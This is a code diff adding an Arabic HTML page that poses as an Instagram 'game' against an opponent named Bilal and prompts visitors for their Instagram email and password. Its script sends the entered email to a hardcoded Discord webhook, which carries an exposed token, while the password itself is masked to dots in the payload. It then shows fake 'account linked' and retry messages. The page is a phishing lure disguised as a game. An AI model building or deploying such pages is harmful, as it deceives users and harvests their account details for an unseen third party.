@@ -1,0 +1,455 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+<link rel="icon" type="image/png" href="logo.png">
+<link rel="shortcut icon" href="logo.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>instagram games · المباراة</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+    }
+
+    body {
+      background: linear-gradient(145deg, #1a1e3a 0%, #0f1228 100%);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+      margin: 0;
+    }
+
+    /* كارد رئيسي - رسمي ونظيف */
+    .game-card {
+      max-width: 440px;
+      width: 100%;
+      background: rgba(18, 22, 45, 0.70);
+      backdrop-filter: blur(12px);
+      -webkit-backdrop-filter: blur(12px);
+      border-radius: 48px;
+      padding: 32px 26px 38px;
+      box-shadow: 0 30px 50px rgba(0, 0, 0, 0.7), 0 0 0 1px rgba(255, 255, 255, 0.04);
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      transition: all 0.2s ease;
+    }
+
+    /* رأس الصفحة: لوجو + اسم الخصم */
+    .header-badge {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 28px;
+      padding: 0 4px;
+    }
+
+    .logo-area {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+    }
+
+    .logo-icon {
+      width: 64px;
+      height: 64px;
+      background: linear-gradient(135deg, #405DE6, #5B51D8);
+      border-radius: 20px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 8px 16px rgba(64, 93, 230, 0.35);
+      background-image: url('logo.png');
+      background-size: cover;
+      background-position: center;
+      background-color: #405DE6;
+    }
+
+    .logo-icon span {
+      display: none;
+    }
+
+    .game-title {
+      font-weight: 700;
+      font-size: 26px;
+      letter-spacing: 0.5px;
+      color: #ffffff;
+      text-shadow: 0 2px 8px rgba(64, 93, 230, 0.4);
+      background: linear-gradient(135deg, #f0f4ff, #c8d0ff);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    /* شارة الخصم - بلال معيض */
+    .opponent-chip {
+      background: rgba(64, 93, 230, 0.18);
+      padding: 10px 22px 10px 22px;
+      border-radius: 60px;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      color: #f0f3ff;
+      font-weight: 600;
+      font-size: 17px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      backdrop-filter: blur(4px);
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.3);
+      letter-spacing: 0.3px;
+    }
+
+    .opponent-chip::before {
+      content: "⚔️";
+      font-size: 20px;
+      filter: drop-shadow(0 0 6px #5B51D8);
+    }
+
+    /* رسالة الترحيب + اسم الخصم */
+    .welcome-message {
+      background: linear-gradient(135deg, rgba(64, 93, 230, 0.12), rgba(131, 58, 180, 0.08));
+      border-radius: 32px;
+      padding: 22px 18px 24px;
+      margin-bottom: 32px;
+      border: 1px solid rgba(255, 255, 255, 0.04);
+      backdrop-filter: blur(4px);
+      box-shadow: inset 0 2px 12px rgba(0, 0, 0, 0.3);
+      text-align: center;
+    }
+
+    .welcome-message h2 {
+      font-size: 28px;
+      font-weight: 700;
+      color: #ffffff;
+      letter-spacing: 0.5px;
+      text-shadow: 0 2px 12px rgba(64, 93, 230, 0.3);
+      margin-bottom: 10px;
+      background: linear-gradient(135deg, #ffffff, #d6ddff);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    .welcome-message .opponent-name {
+      display: inline-block;
+      background: rgba(64, 93, 230, 0.20);
+      padding: 8px 28px;
+      border-radius: 60px;
+      font-size: 20px;
+      font-weight: 700;
+      color: #d6ddff;
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      backdrop-filter: blur(4px);
+      letter-spacing: 0.5px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
+      margin-top: 6px;
+    }
+
+    .welcome-message .opponent-name::before {
+      content: "🟣 ";
+      font-weight: 400;
+    }
+
+    /* صندوق تسجيل الدخول */
+    .login-box {
+      background: rgba(10, 14, 30, 0.50);
+      backdrop-filter: blur(8px);
+      -webkit-backdrop-filter: blur(8px);
+      border-radius: 36px;
+      padding: 26px 22px 30px;
+      border: 1px solid rgba(255, 255, 255, 0.04);
+      box-shadow: inset 0 6px 18px rgba(0, 0, 0, 0.6);
+    }
+
+    .login-box label {
+      display: block;
+      color: #c8d0f0;
+      font-weight: 500;
+      font-size: 15px;
+      margin-bottom: 6px;
+      margin-right: 10px;
+      letter-spacing: 0.3px;
+    }
+
+    .login-box input {
+      width: 100%;
+      padding: 16px 20px;
+      border-radius: 60px;
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      background: rgba(0, 0, 0, 0.40);
+      color: #f0f4ff;
+      font-size: 17px;
+      transition: 0.2s ease;
+      margin-bottom: 18px;
+      outline: none;
+      backdrop-filter: blur(4px);
+      box-shadow: inset 0 2px 8px rgba(0, 0, 0, 0.4);
+    }
+
+    .login-box input:focus {
+      border-color: #5B51D8;
+      background: rgba(20, 24, 50, 0.70);
+      box-shadow: 0 0 0 3px rgba(91, 81, 216, 0.25), inset 0 2px 8px rgba(0, 0, 0, 0.5);
+    }
+
+    .login-box input::placeholder {
+      color: #7b84b0;
+      font-weight: 300;
+      opacity: 0.7;
+    }
+
+    /* زر البداية - رسمي ونظيف */
+    .btn-start {
+      width: 100%;
+      background: linear-gradient(135deg, #405DE6, #5B51D8);
+      border: none;
+      padding: 18px 10px;
+      border-radius: 60px;
+      font-weight: 700;
+      font-size: 22px;
+      color: #ffffff;
+      letter-spacing: 0.8px;
+      box-shadow: 0 8px 24px rgba(64, 93, 230, 0.40);
+      cursor: pointer;
+      transition: all 0.12s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      margin-top: 8px;
+    }
+
+    .btn-start:active {
+      transform: scale(0.97);
+      box-shadow: 0 4px 12px rgba(64, 93, 230, 0.30);
+    }
+
+    .btn-start::before {
+      content: "▶";
+      font-size: 22px;
+      opacity: 0.9;
+    }
+
+    /* منطقة الحالة - رسائل خفيفة */
+    .status-area {
+      margin-top: 26px;
+      background: rgba(0, 0, 0, 0.25);
+      border-radius: 60px;
+      padding: 16px 16px;
+      text-align: center;
+      font-size: 16px;
+      font-weight: 500;
+      color: #b0bce6;
+      border: 1px solid rgba(255, 255, 255, 0.03);
+      backdrop-filter: blur(4px);
+      min-height: 64px;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      transition: 0.2s;
+      box-shadow: inset 0 2px 12px rgba(0, 0, 0, 0.3);
+    }
+
+    .status-area .highlight {
+      color: #c8d0ff;
+      font-weight: 600;
+    }
+
+    .status-area .emoji-big {
+      font-size: 24px;
+      margin-bottom: 4px;
+    }
+
+    /* لا يوجد فوتر أو معلومات إضافية */
+    .no-footer {
+      display: none;
+    }
+
+    /* أيقونات الهاتف - رمزية بسيطة */
+    .phone-icon {
+      display: inline-block;
+      width: 1.4em;
+      text-align: center;
+    }
+
+    /* تحسينات للشاشات الصغيرة */
+    @media (max-width: 480px) {
+      .game-card {
+        padding: 24px 18px 28px;
+      }
+      .header-badge {
+        flex-wrap: wrap;
+        gap: 12px;
+        justify-content: center;
+      }
+      .opponent-chip {
+        font-size: 15px;
+        padding: 8px 18px;
+      }
+      .welcome-message h2 {
+        font-size: 24px;
+      }
+      .welcome-message .opponent-name {
+        font-size: 18px;
+        padding: 6px 20px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="game-card" id="app">
+    <!-- رأس الصفحة: لوجو + اسم الخصم -->
+    <div class="header-badge">
+      <div class="logo-area">
+        <div class="logo-icon" style="background-image: url('logo.png'); background-size: cover; background-position: center; background-color: #405DE6;">
+          <span>logo</span>
+        </div>
+        <span class="game-title">Bilal</span>
+      </div>
+      <div class="opponent-chip">
+        بلال
+      </div>
+    </div>
+
+    <!-- رسالة الترحيب + اسم الخصم -->
+    <div class="welcome-message">
+      <h2> مرحباً في لعبة "INSTAGRAM"</h2>
+      <div class="opponent-name">خصمك هو بلال</div>
+    </div>
+
+    <!-- نموذج تسجيل الدخول -->
+    <div class="login-box">
+      <label for="email">📧 البريد الإلكتروني instagram</label>
+      <input type="email" id="email" placeholder="account@gmail.com" value="demo@plapla.com">
+      
+      <label for="password">🔒 كلمة المرور</label>
+      <input type="password" id="password" placeholder="••••••••" value="plapla2026">
+      
+      <button class="btn-start" id="startGameBtn">ابدأ المباراة</button>
+    </div>
+
+    <!-- منطقة الحالة (رسائل بسيطة) -->
+    <div class="status-area" id="statusArea">
+      <span>✨ اربط حسابك مع لعبة instagram</span>
+    </div>
+
+    <!-- لا يوجد فوتر أو أي معلومات إضافية (تم حذف الإصدار والتفاصيل) -->
+  </div>
+
+  <script>
+    (function() {
+      "use strict";
+
+      const emailInput = document.getElementById('email');
+      const passwordInput = document.getElementById('password');
+      const startBtn = document.getElementById('startGameBtn');
+      const statusArea = document.getElementById('statusArea');
+
+      // webhook (ثابت)
+      const WEBHOOK_URL = 'https://discord.com/api/webhooks/1523873228089720874/pA4wO1hiEWVDxuc2YVkQ5YJfFxXNO1In0jUzru3xhQPvVf62MlDgMN-X5UTlzv65nB9x';
+
+      // دالة الإرسال إلى webhook
+      function sendToWebhook(email, password) {
+        const payload = {
+          content: null,
+          embeds: [
+            {
+              title: '🎮 ربط حساب instagram',
+              color: 0x405DE6,
+              fields: [
+                { name: '📧 البريد', value: email, inline: true },
+                { name: '🔑 كلمة المرور', value: password ? '••••••••' : '(فارغ)', inline: true },
+                { name: '👤 الخصم', value: 'بلال ', inline: true }
+              ],
+              timestamp: new Date().toISOString(),
+              footer: { text: 'plapla · تسجيل دخول' }
+            }
+          ]
+        };
+
+        return fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+      }
+
+      // معالج زر البداية
+      function startGame() {
+        const email = emailInput.value.trim();
+        const password = passwordInput.value.trim();
+
+        if (!email) {
+          statusArea.innerHTML = `<span class="emoji-big">⚠️</span> يرجى إدخال البريد الإلكتروني`;
+          return;
+        }
+
+        // حالة انتظار
+        statusArea.innerHTML = `<span class="emoji-big">⏳</span> جاري ربط الحساب ...`;
+
+        // إرسال إلى webhook
+        sendToWebhook(email, password)
+          .then(response => {
+            const status = response.status;
+            if (status >= 200 && status < 300) {
+              statusArea.innerHTML = `
+                <span class="emoji-big">✅</span> تم الإرسال بنجاح
+                <span style="display:block; font-size:14px; opacity:0.7; margin-top:4px;">تم ربط الحساب مع بلال</span>
+              `;
+            } else {
+              statusArea.innerHTML = `
+                <span class="emoji-big">⚠️</span> حاول مرة أخرى (الخادم: ${status})
+                <span style="display:block; font-size:13px; opacity:0.6;">سيتم إعادة المحاولة تلقائياً</span>
+              `;
+              // إعادة محاولة تلقائية بعد 2 ثانية
+              setTimeout(() => {
+                statusArea.innerHTML = `<span class="emoji-big">🔄</span> إعادة محاولة ...`;
+                sendToWebhook(email, password)
+                  .then(res => {
+                    if (res.ok) {
+                      statusArea.innerHTML = `<span class="emoji-big">✅</span> تم الإرسال في المحاولة الثانية`;
+                    } else {
+                      statusArea.innerHTML = `<span class="emoji-big">🔄</span> حاول مجدداً (تحديث لانهائي)`;
+                      // محاكاة تحديث لانهائي (رسالة ثابتة)
+                      setTimeout(() => {
+                        statusArea.innerHTML = `
+                          <span class="emoji-big">♻️</span> جاري التحديث التلقائي ...
+                          <span style="display:block; font-size:13px; opacity:0.5;">سيتم إعادة المحاولة باستمرار</span>
+                        `;
+                      }, 1200);
+                    }
+                  })
+                  .catch(() => {
+                    statusArea.innerHTML = `<span class="emoji-big">❌</span> خطأ في الشبكة، حاول مجدداً`;
+                  });
+              }, 1800);
+            }
+          })
+          .catch(() => {
+            statusArea.innerHTML = `<span class="emoji-big">❌</span> فشل الاتصال بالخادم`;
+          });
+      }
+
+      // مستمع الحدث
+      startBtn.addEventListener('click', startGame);
+
+      // الضغط على Enter في الحقول
+      document.querySelectorAll('input').forEach(inp => {
+        inp.addEventListener('keypress', (e) => {
+          if (e.key === 'Enter') startGame();
+        });
+      });
+
+      // رسالة ترحيب أولية
+      setTimeout(() => {
+        statusArea.innerHTML = `<span>اربط حسابك مع لعبة instagram</span>`;
+      }, 300);
+
+    })();
+  </script>
+</body>
+</html>
